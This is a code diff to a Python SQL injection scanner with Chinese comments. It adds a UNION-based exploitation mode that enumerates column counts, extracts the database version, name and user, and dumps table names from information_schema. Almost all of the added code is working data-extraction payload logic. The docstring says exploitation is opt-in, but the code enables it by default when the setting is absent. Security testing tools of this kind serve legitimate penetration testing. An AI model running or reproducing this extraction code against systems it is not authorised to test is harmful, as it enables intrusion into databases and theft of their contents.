@@ -6,6 +6,10 @@ v4.0 改进：
   - 测试爬虫发现的真实注入点（URL 参数 + 表单），而非仅猜测参数名
   - 并发测试各注入点
   - 时延盲注：先测基线响应时间，再二次确认，显著降低误报
+
+v12.2（config.exploit=True）：
+  - UNION 联合查询判定（列数 1..10 逐位试探）+ 直接取 version()/database()/user()
+  - MySQL 元数据枚举库表（information_schema），证明数据可实际取出
 """
 import re
 import time
@@ -82,7 +86,88 @@ class SQLiScanner(BaseScanner):
             return f"{pname}@{url}"
         if self._time_based(url, method, params, pname):
             return f"{pname}@{url}"
+        if getattr(self.config, "exploit", True):
+            if self._union_based(url, method, params, pname):
+                return f"{pname}@{url}"
         return None
+
+    # ---------- v12.2 利用级：UNION 联合查询取数 ----------
+
+    def _union_based(self, url, method, params, pname):
+        """判定 UNION 注入并直接取 version()/database()/user() 与表名。"""
+        base = self._req(method, url, dict(params))
+        if base is None:
+            return False
+        base_text = base.text or ""
+        prefix = str(params.get(pname, "1"))
+
+        for cols in range(1, 11):
+            marks = [f"wvsu{cols}x{i}" for i in range(1, cols + 1)]
+            payload = self._union_payload(prefix, [f"'{m}'" for m in marks])
+            r = self._req(method, url, {**params, pname: payload})
+            if r is None:
+                continue
+            body = r.text or ""
+            hit = [(i, m) for i, m in enumerate(marks, 1) if m in body and m not in base_text]
+            if not hit:
+                continue
+
+            pos, _ = hit[0]
+            log("VULN", f"[UNION 注入] 参数 {pname}: {cols} 列，回显列 {pos}")
+            extracted = self._union_extract(url, method, params, pname, prefix,
+                                            cols, pos)
+            self.add("SQL 注入", "CRITICAL",
+                     f"[UNION 注入] 参数 '{pname}' 可联合查询取数"
+                     + (f"；已取到 {extracted}" if extracted else ""),
+                     evidence=(f"payload={payload}\n{extracted or 'union 回显列已确认'}"),
+                     url=url, confidence="确认" if extracted else "疑似",
+                     tag=f"sqli-union:{pname}@{url}")
+            self._union_dump_tables(url, method, params, pname, prefix, cols, pos)
+            return True
+        return False
+
+    @staticmethod
+    def _union_payload(prefix, exprs):
+        return f"{prefix}' UNION SELECT " + ",".join(exprs) + "-- -"
+
+    def _union_extract(self, url, method, params, pname, prefix, cols, pos):
+        """在回显列上取 version()/database()/user()。"""
+        expr = "concat(0x7c7c,version(),0x7c7c,database(),0x7c7c,user(),0x7c7c)"
+        exprs = ["NULL"] * cols
+        exprs[pos - 1] = expr
+        payload = self._union_payload(prefix, exprs)
+        r = self._req(method, url, {**params, pname: payload})
+        if r is None:
+            return ""
+        m = re.search(r"\|\|([^|]{1,200})\|\|([^|]{1,100})\|\|([^|]{1,100})\|\|", r.text or "")
+        if not m:
+            return ""
+        ver, db, user = m.group(1).strip(), m.group(2).strip(), m.group(3).strip()
+        log("VULN", f"[UNION 取数] version={ver} db={db} user={user}")
+        return f"version={ver} database={db} user={user}"
+
+    def _union_dump_tables(self, url, method, params, pname, prefix, cols, pos):
+        """MySQL 元数据取表名（前 N 个），用于证明数据可取。"""
+        limit = max(1, int(getattr(self.config, "dump_limit", 20)))
+        expr = ("concat(0x7c,("
+                "SELECT group_concat(table_name separator 0x2c) "
+                "FROM information_schema.tables "
+                f"WHERE table_schema=database() LIMIT {limit}),0x7c)")
+        exprs = ["NULL"] * cols
+        exprs[pos - 1] = expr
+        payload = self._union_payload(prefix, exprs)
+        r = self._req(method, url, {**params, pname: payload})
+        if r is None:
+            return
+        m = re.search(r"\|([A-Za-z0-9_\-, ]{3,500})\|", r.text or "")
+        if not m:
+            return
+        tables = m.group(1).strip()
+        log("VULN", f"[UNION 取表] {tables[:120]}")
+        self.add("SQL 注入", "CRITICAL",
+                 f"[UNION 取表] 参数 '{pname}' 可枚举库表: {tables[:200]}",
+                 evidence=f"payload={payload}\ntables={tables[:400]}",
+                 url=url, confidence="确认", tag=f"sqli-tables:{pname}@{url}")
 
     def _error_based(self, url, method, params, pname):
         for payload in ERROR_PAYLOADS:
